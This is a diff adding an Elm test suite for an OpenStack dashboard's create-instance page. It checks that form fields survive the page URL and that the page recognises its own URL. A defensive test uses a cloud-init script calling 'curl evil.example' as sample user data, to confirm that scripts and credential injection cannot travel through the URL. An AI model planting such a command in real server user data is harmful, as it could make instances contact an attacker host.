@@ -1,0 +1,255 @@
+module Tests.Page.ServerCreate exposing (formFieldsSuite, ownUrlSuite)
+
+import Dict
+import Expect
+import OpenStack.Types as OSTypes
+import Page.ServerCreate
+import Route
+import State.Navigation exposing (Navigation(..))
+import Style.Widgets.NumericTextInput.Types exposing (NumericTextInput(..))
+import Test exposing (Test, describe, test)
+import Types.HelperTypes exposing (FloatingIpAssignmentStatus(..), FloatingIpOption(..), FloatingIpReuseOption(..), SelectedFlavor(..))
+import Types.View exposing (ProjectViewConstructor(..), ViewState(..))
+import Url
+
+
+flavor : OSTypes.FlavorId -> Int -> OSTypes.Flavor
+flavor id vcpu =
+    { id = id
+    , name = id
+    , description = Nothing
+    , vcpu = vcpu
+    , ram_mb = 1024 * vcpu
+    , disk_root = 20
+    , disk_ephemeral = 0
+    , extra_specs = []
+    }
+
+
+smallFlavor : OSTypes.Flavor
+smallFlavor =
+    flavor "f-small" 1
+
+
+bigFlavor : OSTypes.Flavor
+bigFlavor =
+    flavor "f-big" 8
+
+
+flavors : List OSTypes.Flavor
+flavors =
+    [ smallFlavor, bigFlavor ]
+
+
+{-| The form as `Page.ServerCreate.init` leaves it before reading the page URL, for a project whose
+user has a key and a default security group.
+-}
+untouchedForm : Page.ServerCreate.Model
+untouchedForm =
+    Page.ServerCreate.withFormDefaults
+        { serverName = ""
+        , imageUuid = "img-1"
+        , imageName = "Ubuntu"
+        , restrictFlavorIds = Nothing
+        , count = 1
+        , selectedFlavor = DefaultFlavorSelection
+        , volSizeTextInput = Nothing
+        , userDataTemplate = "#cloud-config\n"
+        , networkUuid = Nothing
+        , showAdvancedOptions = False
+        , keypairName = Just "my-key"
+        , securityGroupUuid = Just "sg-default"
+        , deployGuacamole = Just True
+        , deployDesktopEnvironment = False
+        , installOperatingSystemUpdates = True
+        , floatingIpCreationOption = Automatic
+        , includeWorkflow = False
+        , workflowInputRepository = ""
+        , workflowInputReference = ""
+        , workflowInputPath = ""
+        , workflowInputIsValid = Nothing
+        , injectOpenStackCredentials = False
+        , showFormInvalidToggleTip = False
+        , createServerAttempted = False
+        , randomServerName = ""
+        , requestedFlavorId = Nothing
+        , defaultFormFields = Dict.empty
+        }
+
+
+{-| Write the form into its URL fields and read them back into an untouched form.
+-}
+throughUrl : Page.ServerCreate.Model -> Page.ServerCreate.Model
+throughUrl model =
+    Page.ServerCreate.applyFormFields (Just flavors) (Page.ServerCreate.formFields model) untouchedForm
+
+
+formFieldsSuite : Test
+formFieldsSuite =
+    describe "the create instance form in its URL"
+        [ test "an untouched form puts nothing in the URL" <|
+            \_ -> Expect.equal Dict.empty (Page.ServerCreate.formFields untouchedForm)
+        , describe "a changed field survives the URL"
+            (List.map
+                (\( description, model ) ->
+                    test description <|
+                        \_ -> Expect.equal model (throughUrl model)
+                )
+                [ ( "name", { untouchedForm | serverName = "web 1+é" } )
+                , ( "count", { untouchedForm | count = 3 } )
+                , ( "flavor", { untouchedForm | selectedFlavor = WithSelectedFlavor bigFlavor } )
+                , ( "volume size", { untouchedForm | volSizeTextInput = Just (ValidNumericTextInput 40) } )
+                , ( "a blank volume size", { untouchedForm | volSizeTextInput = Just BlankNumericTextInput } )
+                , ( "an invalid volume size", { untouchedForm | volSizeTextInput = Just (InvalidNumericTextInput "4x") } )
+                , ( "network", { untouchedForm | networkUuid = Just "net-1" } )
+                , ( "no floating IP", { untouchedForm | floatingIpCreationOption = DoNotUseFloatingIp } )
+                , ( "a new floating IP", { untouchedForm | floatingIpCreationOption = UseFloatingIp CreateNewFloatingIp Unknown } )
+                , ( "an existing floating IP", { untouchedForm | floatingIpCreationOption = UseFloatingIp (UseExistingFloatingIp "ip-1") Unknown } )
+                , ( "another key", { untouchedForm | keypairName = Just "other-key" } )
+                , ( "no key, where the form chose one", { untouchedForm | keypairName = Nothing } )
+                , ( "no security group, where the form chose one", { untouchedForm | securityGroupUuid = Nothing } )
+                , ( "desktop environment", { untouchedForm | deployDesktopEnvironment = True } )
+                , ( "skip operating system updates", { untouchedForm | installOperatingSystemUpdates = False } )
+                , ( "advanced options shown", { untouchedForm | showAdvancedOptions = True } )
+                ]
+            )
+        , test "a field set back to how the form opened leaves the URL" <|
+            \_ ->
+                Expect.equal Dict.empty
+                    (Page.ServerCreate.formFields { untouchedForm | count = 1, keypairName = Just "my-key", serverName = "" })
+        , test "a network or security group the page chooses once they load stays out of the URL" <|
+            \_ ->
+                Expect.equal Dict.empty
+                    ({ untouchedForm | networkUuid = Just "net-auto", securityGroupUuid = Just "sg-late" }
+                        |> Page.ServerCreate.withFormDefault "network"
+                        |> Page.ServerCreate.withFormDefault "securitygroup"
+                        |> Page.ServerCreate.formFields
+                    )
+        , test "a network the user picks after the page chose one is written to the URL" <|
+            \_ ->
+                let
+                    chosenByPage =
+                        Page.ServerCreate.withFormDefault "network" { untouchedForm | networkUuid = Just "net-auto" }
+                in
+                Expect.equal (Dict.singleton "network" "net-mine")
+                    (Page.ServerCreate.formFields { chosenByPage | networkUuid = Just "net-mine" })
+        , test "a field emptied where the form chose a value is written as an empty value" <|
+            \_ ->
+                Expect.equal (Dict.singleton "keypair" "")
+                    (Page.ServerCreate.formFields { untouchedForm | keypairName = Nothing })
+        , describe "a flavor"
+            [ test "waits as a request until the project's flavors load, and stays in the URL meanwhile" <|
+                \_ ->
+                    let
+                        requested =
+                            Page.ServerCreate.applyFormFields Nothing (Dict.singleton "flavor" "f-big") untouchedForm
+                    in
+                    Expect.equal
+                        ( Just "f-big", DefaultFlavorSelection, Dict.singleton "flavor" "f-big" )
+                        ( requested.requestedFlavorId, requested.selectedFlavor, Page.ServerCreate.formFields requested )
+            , test "that the form does not offer falls back to the default" <|
+                \_ ->
+                    let
+                        restricted =
+                            { untouchedForm | restrictFlavorIds = Just [ "f-big" ] }
+                                |> Page.ServerCreate.applyFormFields (Just flavors) (Dict.singleton "flavor" "f-big")
+                    in
+                    Expect.equal ( Nothing, DefaultFlavorSelection ) ( restricted.requestedFlavorId, restricted.selectedFlavor )
+            , test "that no longer exists falls back to the default" <|
+                \_ ->
+                    let
+                        unknown =
+                            Page.ServerCreate.applyFormFields (Just flavors) (Dict.singleton "flavor" "f-gone") untouchedForm
+                    in
+                    Expect.equal ( Nothing, DefaultFlavorSelection ) ( unknown.requestedFlavorId, unknown.selectedFlavor )
+            ]
+        , describe "a value the form cannot use leaves the field as it was"
+            (List.map
+                (\( key, value ) ->
+                    test (key ++ "=" ++ value) <|
+                        \_ ->
+                            Expect.equal untouchedForm
+                                (Page.ServerCreate.applyFormFields (Just flavors) (Dict.singleton key value) untouchedForm)
+                )
+                [ ( "count", "0" )
+                , ( "count", "many" )
+                , ( "desktop", "yes" )
+                , ( "colour", "blue" )
+                ]
+            )
+        , test "a workflow survives the URL and is validated on arrival" <|
+            \_ ->
+                let
+                    restored =
+                        throughUrl
+                            { untouchedForm
+                                | includeWorkflow = True
+                                , workflowInputRepository = "https://github.com/exosphere/example"
+                                , workflowInputReference = "main"
+                            }
+                in
+                Expect.equal
+                    ( True, ( "https://github.com/exosphere/example", "main", "" ), True )
+                    ( restored.includeWorkflow
+                    , ( restored.workflowInputRepository, restored.workflowInputReference, restored.workflowInputPath )
+                    , restored.workflowInputIsValid /= Nothing
+                    )
+        , describe "cloud-init and credential injection never reach the URL"
+            [ test "changing them puts nothing in the URL" <|
+                \_ ->
+                    Expect.equal Dict.empty
+                        (Page.ServerCreate.formFields
+                            { untouchedForm | userDataTemplate = "#!/bin/sh\ncurl evil.example", injectOpenStackCredentials = True }
+                        )
+            , test "a URL cannot set them" <|
+                \_ ->
+                    Expect.equal untouchedForm
+                        (Page.ServerCreate.applyFormFields (Just flavors)
+                            (Dict.fromList [ ( "userdata", "#!/bin/sh" ), ( "userDataTemplate", "#!/bin/sh" ), ( "injectOpenStackCredentials", "true" ), ( "injectcredentials", "true" ) ])
+                            untouchedForm
+                        )
+            ]
+        ]
+
+
+{-| The page writes its form into its URL with `Route.replaceUrl`, so it must recognise that URL as
+its own when it comes back through `onUrlChange`, or every keystroke would rebuild the form.
+-}
+ownUrlSuite : Test
+ownUrlSuite =
+    let
+        echo : Maybe String -> Page.ServerCreate.Model -> Maybe Navigation
+        echo maybePathPrefix model =
+            let
+                viewState =
+                    ProjectView { projectUuid = "proj-1", regionId = Just "RegionOne" } (ServerCreate model)
+            in
+            State.Navigation.viewStateToRoute viewState
+                |> Maybe.andThen (\route -> Url.fromString ("http://example.com" ++ Route.toUrl maybePathPrefix route))
+                |> Maybe.map (Route.fromUrl maybePathPrefix Route.PageNotFound)
+                |> Maybe.map (State.Navigation.classify { credentialFileLoginChainIsActive = False } viewState)
+    in
+    describe "the create instance page recognises its own URL"
+        (List.concatMap
+            (\( description, model ) ->
+                List.map
+                    (\maybePathPrefix ->
+                        test (description ++ Maybe.withDefault "" (Maybe.map (\prefix -> " under /" ++ prefix) maybePathPrefix)) <|
+                            \_ -> Expect.equal (Just SamePage) (echo maybePathPrefix model)
+                    )
+                    [ Nothing, Just "exosphere" ]
+            )
+            [ ( "an untouched form", untouchedForm )
+            , ( "a form with fields changed"
+              , { untouchedForm
+                    | serverName = "web 1+ & é"
+                    , count = 2
+                    , selectedFlavor = WithSelectedFlavor bigFlavor
+                    , keypairName = Nothing
+                    , volSizeTextInput = Just (InvalidNumericTextInput "4x")
+                    , restrictFlavorIds = Just [ "f-small" ]
+                }
+              )
+            , ( "a form waiting on a requested flavor", { untouchedForm | requestedFlavorId = Just "f-big" } )
+            ]
+        )
